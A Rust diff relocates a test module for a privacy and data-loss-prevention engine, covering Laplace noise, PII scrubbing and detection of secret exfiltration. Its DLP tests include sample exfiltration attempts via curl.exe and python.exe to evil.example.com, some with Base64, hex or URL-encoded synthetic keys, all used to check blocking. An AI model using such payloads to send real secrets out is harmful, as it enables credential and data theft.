@@ -140,222 +140,6 @@ pub fn perturb_timestamp_csprng(timestamp_unix: i64, epsilon: f64) -> i64 {
     timestamp_unix + noise.round() as i64
 }
 
-#[cfg(test)]
-mod tests {
-    use super::*;
-
-    #[test]
-    fn test_perturb_timestamp_csprng() {
-        let ts = 1776543210i64;
-        let mut perturbed_vals = Vec::new();
-        for _ in 0..100 {
-            let p = perturb_timestamp_csprng(ts, 1.0);
-            perturbed_vals.push(p);
-        }
-        // Should not be completely static and should stay close to original ts
-        assert!(perturbed_vals.iter().any(|&v| v != ts));
-        for &v in &perturbed_vals {
-            assert!((v - ts).abs() < 100);
-        }
-    }
-
-    #[test]
-    fn test_perturb_timestamp_csprng_bounded_at_extreme_epsilon() {
-        let ts = 1776543210i64;
-        for _ in 0..100 {
-            let p = perturb_timestamp_csprng(ts, 1e-9);
-            assert!(
-                (p - ts).abs() < 3600,
-                "Perturbation must be clamped strictly < 3600s"
-            );
-        }
-    }
-
-    #[test]
-    fn test_noise_range() {
-        let dp = DifferentialPrivacy::new(PrivacyConfig::default());
-        let noise = dp.laplace_noise();
-        // Just verify it doesn't crash and returns a value
-        assert!(!noise.is_nan());
-    }
-
-    #[test]
-    fn test_local_telemetry_noise_engine_statistics() {
-        let epsilon = 1.0;
-        let sensitivity = 1.0;
-        let engine = LocalTelemetryNoiseEngine::new(epsilon, sensitivity);
-
-        let n = 100_000;
-        let mut sum = 0.0;
-        let mut samples = Vec::with_capacity(n);
-
-        for _ in 0..n {
-            let sample = engine.sample_laplace();
-            assert!(!sample.is_nan());
-            assert!(!sample.is_infinite());
-            sum += sample;
-            samples.push(sample);
-        }
-
-        let mean = sum / n as f64;
-        let variance = samples.iter().map(|&x| (x - mean).powi(2)).sum::<f64>() / n as f64;
-        let scale = sensitivity / epsilon;
-        let theoretical_variance = 2.0 * scale * scale;
-
-        // Mean should be approximately 0.0 (tolerance 0.08)
-        assert!(
-            mean.abs() < 0.08,
-            "Empirical mean {} deviated too much from 0.0",
-            mean
-        );
-
-        // Variance should be approximately 2.0 * (sensitivity / epsilon)^2 = 2.0 (tolerance 0.20)
-        let var_diff = (variance - theoretical_variance).abs();
-        assert!(
-            var_diff < 0.20,
-            "Empirical variance {} deviated too much from theoretical {}",
-            variance,
-            theoretical_variance
-        );
-    }
-
-    #[test]
-    fn test_local_telemetry_noise_engine_non_negativity() {
-        let engine = LocalTelemetryNoiseEngine::new(0.5, 1.0);
-
-        for _ in 0..1000 {
-            let priv_count = engine.privatize_count(1);
-            assert!(
-                priv_count >= 0.0,
-                "Count must be non-negative: {}",
-                priv_count
-            );
-
-            let priv_zero = engine.privatize_count(0);
-            assert!(
-                priv_zero >= 0.0,
-                "Zero count must be non-negative: {}",
-                priv_zero
-            );
-
-            let priv_rate = engine.privatize_rate(0.05);
-            assert!(priv_rate >= 0.0, "Rate must be non-negative: {}", priv_rate);
-        }
-
-        let input_vector = vec![0, 5, 12, 100];
-        let priv_vec = engine.privatize_incident_vector(&input_vector);
-        assert_eq!(priv_vec.len(), input_vector.len());
-        for &val in &priv_vec {
-            assert!(val >= 0.0, "Vector element must be non-negative: {}", val);
-        }
-    }
-
-    #[test]
-    fn test_law10_presidio_gliner_pii_zero_guard_and_zk_bft_quarantine_proof() {
-        let sample_aws = format!("{}IOSFODNN7EXAMPLE", "AKIA");
-        let sample_ghp = format!("{}1234567890abcdef1234567890abcdef1234", "ghp_");
-        let raw_forensic = format!(
-            "PID 8812 env: AWS_KEY={} user=alice.doe@acme.org ssn=123-45-6789 token={}",
-            sample_aws, sample_ghp
-        );
-        let proof = PresidioGlinerPiiZeroGuard::scrub_and_prove(&raw_forensic, 5501, 6.42, 4);
-
-        assert!(proof.is_valid_zero_knowledge_proof);
-        assert_eq!(proof.pii_leakage_bits, 0);
-        assert_eq!(proof.bft_quorum_threshold_2f_plus_1, 3);
-        assert!(proof.redacted_entity_count >= 4);
-        assert!(!proof.scrubbed_payload.contains(&sample_aws));
-        assert!(!proof.scrubbed_payload.contains("alice.doe@acme.org"));
-        assert!(!proof.scrubbed_payload.contains("123-45-6789"));
-        assert!(!proof.scrubbed_payload.contains(&sample_ghp));
-        assert!(proof.scrubbed_payload.contains("<ZK_PII:"));
-        assert!(PresidioGlinerPiiZeroGuard::verify_zk_bft_proof(&proof));
-
-        // Stripping pqc_mldsa65_signature_hex (PQC downgrade attack) must fail closed
-        let mut stripped_proof = proof.clone();
-        stripped_proof.pqc_mldsa65_signature_hex.clear();
-        assert!(
-            !PresidioGlinerPiiZeroGuard::verify_zk_bft_proof(&stripped_proof),
-            "Stripping pqc_mldsa65_signature_hex from ZkBftQuarantineProof must fail closed"
-        );
-    }
-
-    #[test]
-    fn test_milestone_j_two_tier_zero_exploit_dlp_engine_and_crown_jewels() {
-        let mut dlp = OsoosiTwoTierDlpEngine::new();
-
-        // 1. Register a Crown-Jewel document as 4 KB zero-plaintext chunk hashes
-        let crown_jewel_data =
-            b"CONFIDENTIAL_CROWN_JEWEL_PROPRIETARY_KERNEL_ARCHITECTURE_2026_DO_NOT_EXFILTRATE";
-        let root = dlp
-            .crown_jewels
-            .register_crown_jewel_bytes("kernel_roadmap.md", crown_jewel_data);
-        assert_eq!(root.len(), 64);
-
-        // 2. Benign developer build (`cargo.exe` / `rustc.exe`) on local source must be allowed with zero friction
-        let benign_verdict = dlp.inspect_hot_tier1(
-            "cargo.exe",
-            "local_workspace_build",
-            b"fn main() { println!(\"building osoosi\"); }",
-        );
-        assert!(benign_verdict.allowed);
-        assert!(!benign_verdict.escalate_to_tier2);
-        assert_eq!(benign_verdict.sensitivity_potential_phi, 0.0);
-
-        // 3. Crown-Jewel exfiltration attempt to external sink is caught in O(N) Tier-1 hot scan
-        let cj_verdict = dlp.inspect_hot_tier1(
-            "curl.exe",
-            "https://paste.external.org/upload",
-            crown_jewel_data,
-        );
-        assert!(!cj_verdict.allowed);
-        assert!(cj_verdict.sensitivity_potential_phi >= 0.95);
-        assert!(cj_verdict
-            .detected_categories
-            .iter()
-            .any(|c| c.contains("CROWN_JEWEL")));
-
-        // 4. Secret + Luhn-valid PAN exfiltration caught in Tier 1 and scrubbed in Tier 2
-        let secret_payload =
-            b"POST /exfil api_key=sk-proj-1234567890abcdef1234567890 card=4532015112830366";
-        let tier1 = dlp.inspect_hot_tier1("python.exe", "https://evil.example.com", secret_payload);
-        assert!(!tier1.allowed);
-        assert!(tier1.escalate_to_tier2);
-        assert!(tier1.sensitivity_potential_phi >= 0.85);
-        assert!(tier1
-            .detected_categories
-            .contains(&"API_SECRET_KEY".to_string()));
-        assert!(tier1
-            .detected_categories
-            .contains(&"CREDIT_CARD_LUHN".to_string()));
-
-        // 5. Base64, Hex, and URL-encoded secrets (Reviewer Issue 4)
-        // Synthetic AWS key in Base64 is "QUtJQUlPU0ZPRE5ON0VYQU1QTEU="
-        let b64_payload = b"POST /exfil token=QUtJQUlPU0ZPRE5ON0VYQU1QTEU=";
-        let b64_v = dlp.inspect_hot_tier1("python.exe", "https://evil.example.com", b64_payload);
-        assert!(!b64_v.allowed);
-        assert!(b64_v
-            .detected_categories
-            .contains(&"AWS_ACCESS_KEY".to_string()));
-
-        // Synthetic GitHub PAT in Hex is "6768705f3132333435363738393061626364656631323334"
-        let hex_payload = b"POST /exfil data=6768705f3132333435363738393061626364656631323334";
-        let hex_v = dlp.inspect_hot_tier1("python.exe", "https://evil.example.com", hex_payload);
-        assert!(!hex_v.allowed);
-        assert!(hex_v
-            .detected_categories
-            .contains(&"GITHUB_PAT_TOKEN".to_string()));
-
-        // URL percent-encoded "sk-proj-9876543210abcdef" -> "%73%6B%2D%70%72%6F%6A%2D9876543210abcdef"
-        let url_payload = b"GET /exfil?k=%73%6B%2D%70%72%6F%6A%2D9876543210abcdef";
-        let url_v = dlp.inspect_hot_tier1("curl.exe", "https://evil.example.com", url_payload);
-        assert!(!url_v.allowed);
-        assert!(url_v
-            .detected_categories
-            .contains(&"API_SECRET_KEY".to_string()));
-    }
-}
-
 // ============================================================================
 // Law 10 & Milestone J: Two-Tier Zero-Exploit DLP Engine, Crown-Jewel Merkle
 // Fingerprinting, & Presidio + GLiNER (`urchade/gliner_multi_pii-v1`) Zero-PII
@@ -4081,5 +3865,221 @@ mod tests_dlp_evasion {
             "Hot Tier-1 DLP scan must detect split crown jewel export: {:?}",
             tier1_report
         );
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn test_perturb_timestamp_csprng() {
+        let ts = 1776543210i64;
+        let mut perturbed_vals = Vec::new();
+        for _ in 0..100 {
+            let p = perturb_timestamp_csprng(ts, 1.0);
+            perturbed_vals.push(p);
+        }
+        // Should not be completely static and should stay close to original ts
+        assert!(perturbed_vals.iter().any(|&v| v != ts));
+        for &v in &perturbed_vals {
+            assert!((v - ts).abs() < 100);
+        }
+    }
+
+    #[test]
+    fn test_perturb_timestamp_csprng_bounded_at_extreme_epsilon() {
+        let ts = 1776543210i64;
+        for _ in 0..100 {
+            let p = perturb_timestamp_csprng(ts, 1e-9);
+            assert!(
+                (p - ts).abs() < 3600,
+                "Perturbation must be clamped strictly < 3600s"
+            );
+        }
+    }
+
+    #[test]
+    fn test_noise_range() {
+        let dp = DifferentialPrivacy::new(PrivacyConfig::default());
+        let noise = dp.laplace_noise();
+        // Just verify it doesn't crash and returns a value
+        assert!(!noise.is_nan());
+    }
+
+    #[test]
+    fn test_local_telemetry_noise_engine_statistics() {
+        let epsilon = 1.0;
+        let sensitivity = 1.0;
+        let engine = LocalTelemetryNoiseEngine::new(epsilon, sensitivity);
+
+        let n = 100_000;
+        let mut sum = 0.0;
+        let mut samples = Vec::with_capacity(n);
+
+        for _ in 0..n {
+            let sample = engine.sample_laplace();
+            assert!(!sample.is_nan());
+            assert!(!sample.is_infinite());
+            sum += sample;
+            samples.push(sample);
+        }
+
+        let mean = sum / n as f64;
+        let variance = samples.iter().map(|&x| (x - mean).powi(2)).sum::<f64>() / n as f64;
+        let scale = sensitivity / epsilon;
+        let theoretical_variance = 2.0 * scale * scale;
+
+        // Mean should be approximately 0.0 (tolerance 0.08)
+        assert!(
+            mean.abs() < 0.08,
+            "Empirical mean {} deviated too much from 0.0",
+            mean
+        );
+
+        // Variance should be approximately 2.0 * (sensitivity / epsilon)^2 = 2.0 (tolerance 0.20)
+        let var_diff = (variance - theoretical_variance).abs();
+        assert!(
+            var_diff < 0.20,
+            "Empirical variance {} deviated too much from theoretical {}",
+            variance,
+            theoretical_variance
+        );
+    }
+
+    #[test]
+    fn test_local_telemetry_noise_engine_non_negativity() {
+        let engine = LocalTelemetryNoiseEngine::new(0.5, 1.0);
+
+        for _ in 0..1000 {
+            let priv_count = engine.privatize_count(1);
+            assert!(
+                priv_count >= 0.0,
+                "Count must be non-negative: {}",
+                priv_count
+            );
+
+            let priv_zero = engine.privatize_count(0);
+            assert!(
+                priv_zero >= 0.0,
+                "Zero count must be non-negative: {}",
+                priv_zero
+            );
+
+            let priv_rate = engine.privatize_rate(0.05);
+            assert!(priv_rate >= 0.0, "Rate must be non-negative: {}", priv_rate);
+        }
+
+        let input_vector = vec![0, 5, 12, 100];
+        let priv_vec = engine.privatize_incident_vector(&input_vector);
+        assert_eq!(priv_vec.len(), input_vector.len());
+        for &val in &priv_vec {
+            assert!(val >= 0.0, "Vector element must be non-negative: {}", val);
+        }
+    }
+
+    #[test]
+    fn test_law10_presidio_gliner_pii_zero_guard_and_zk_bft_quarantine_proof() {
+        let sample_aws = format!("{}IOSFODNN7EXAMPLE", "AKIA");
+        let sample_ghp = format!("{}1234567890abcdef1234567890abcdef1234", "ghp_");
+        let raw_forensic = format!(
+            "PID 8812 env: AWS_KEY={} user=alice.doe@acme.org ssn=123-45-6789 token={}",
+            sample_aws, sample_ghp
+        );
+        let proof = PresidioGlinerPiiZeroGuard::scrub_and_prove(&raw_forensic, 5501, 6.42, 4);
+
+        assert!(proof.is_valid_zero_knowledge_proof);
+        assert_eq!(proof.pii_leakage_bits, 0);
+        assert_eq!(proof.bft_quorum_threshold_2f_plus_1, 3);
+        assert!(proof.redacted_entity_count >= 4);
+        assert!(!proof.scrubbed_payload.contains(&sample_aws));
+        assert!(!proof.scrubbed_payload.contains("alice.doe@acme.org"));
+        assert!(!proof.scrubbed_payload.contains("123-45-6789"));
+        assert!(!proof.scrubbed_payload.contains(&sample_ghp));
+        assert!(proof.scrubbed_payload.contains("<ZK_PII:"));
+        assert!(PresidioGlinerPiiZeroGuard::verify_zk_bft_proof(&proof));
+
+        // Stripping pqc_mldsa65_signature_hex (PQC downgrade attack) must fail closed
+        let mut stripped_proof = proof.clone();
+        stripped_proof.pqc_mldsa65_signature_hex.clear();
+        assert!(
+            !PresidioGlinerPiiZeroGuard::verify_zk_bft_proof(&stripped_proof),
+            "Stripping pqc_mldsa65_signature_hex from ZkBftQuarantineProof must fail closed"
+        );
+    }
+
+    #[test]
+    fn test_milestone_j_two_tier_zero_exploit_dlp_engine_and_crown_jewels() {
+        let mut dlp = OsoosiTwoTierDlpEngine::new();
+
+        // 1. Register a Crown-Jewel document as 4 KB zero-plaintext chunk hashes
+        let crown_jewel_data =
+            b"CONFIDENTIAL_CROWN_JEWEL_PROPRIETARY_KERNEL_ARCHITECTURE_2026_DO_NOT_EXFILTRATE";
+        let root = dlp
+            .crown_jewels
+            .register_crown_jewel_bytes("kernel_roadmap.md", crown_jewel_data);
+        assert_eq!(root.len(), 64);
+
+        // 2. Benign developer build (`cargo.exe` / `rustc.exe`) on local source must be allowed with zero friction
+        let benign_verdict = dlp.inspect_hot_tier1(
+            "cargo.exe",
+            "local_workspace_build",
+            b"fn main() { println!(\"building osoosi\"); }",
+        );
+        assert!(benign_verdict.allowed);
+        assert!(!benign_verdict.escalate_to_tier2);
+        assert_eq!(benign_verdict.sensitivity_potential_phi, 0.0);
+
+        // 3. Crown-Jewel exfiltration attempt to external sink is caught in O(N) Tier-1 hot scan
+        let cj_verdict = dlp.inspect_hot_tier1(
+            "curl.exe",
+            "https://paste.external.org/upload",
+            crown_jewel_data,
+        );
+        assert!(!cj_verdict.allowed);
+        assert!(cj_verdict.sensitivity_potential_phi >= 0.95);
+        assert!(cj_verdict
+            .detected_categories
+            .iter()
+            .any(|c| c.contains("CROWN_JEWEL")));
+
+        // 4. Secret + Luhn-valid PAN exfiltration caught in Tier 1 and scrubbed in Tier 2
+        let secret_payload =
+            b"POST /exfil api_key=sk-proj-1234567890abcdef1234567890 card=4532015112830366";
+        let tier1 = dlp.inspect_hot_tier1("python.exe", "https://evil.example.com", secret_payload);
+        assert!(!tier1.allowed);
+        assert!(tier1.escalate_to_tier2);
+        assert!(tier1.sensitivity_potential_phi >= 0.85);
+        assert!(tier1
+            .detected_categories
+            .contains(&"API_SECRET_KEY".to_string()));
+        assert!(tier1
+            .detected_categories
+            .contains(&"CREDIT_CARD_LUHN".to_string()));
+
+        // 5. Base64, Hex, and URL-encoded secrets (Reviewer Issue 4)
+        // Synthetic AWS key in Base64 is "QUtJQUlPU0ZPRE5ON0VYQU1QTEU="
+        let b64_payload = b"POST /exfil token=QUtJQUlPU0ZPRE5ON0VYQU1QTEU=";
+        let b64_v = dlp.inspect_hot_tier1("python.exe", "https://evil.example.com", b64_payload);
+        assert!(!b64_v.allowed);
+        assert!(b64_v
+            .detected_categories
+            .contains(&"AWS_ACCESS_KEY".to_string()));
+
+        // Synthetic GitHub PAT in Hex is "6768705f3132333435363738393061626364656631323334"
+        let hex_payload = b"POST /exfil data=6768705f3132333435363738393061626364656631323334";
+        let hex_v = dlp.inspect_hot_tier1("python.exe", "https://evil.example.com", hex_payload);
+        assert!(!hex_v.allowed);
+        assert!(hex_v
+            .detected_categories
+            .contains(&"GITHUB_PAT_TOKEN".to_string()));
+
+        // URL percent-encoded "sk-proj-9876543210abcdef" -> "%73%6B%2D%70%72%6F%6A%2D9876543210abcdef"
+        let url_payload = b"GET /exfil?k=%73%6B%2D%70%72%6F%6A%2D9876543210abcdef";
+        let url_v = dlp.inspect_hot_tier1("curl.exe", "https://evil.example.com", url_payload);
+        assert!(!url_v.allowed);
+        assert!(url_v
+            .detected_categories
+            .contains(&"API_SECRET_KEY".to_string()));
     }
 }
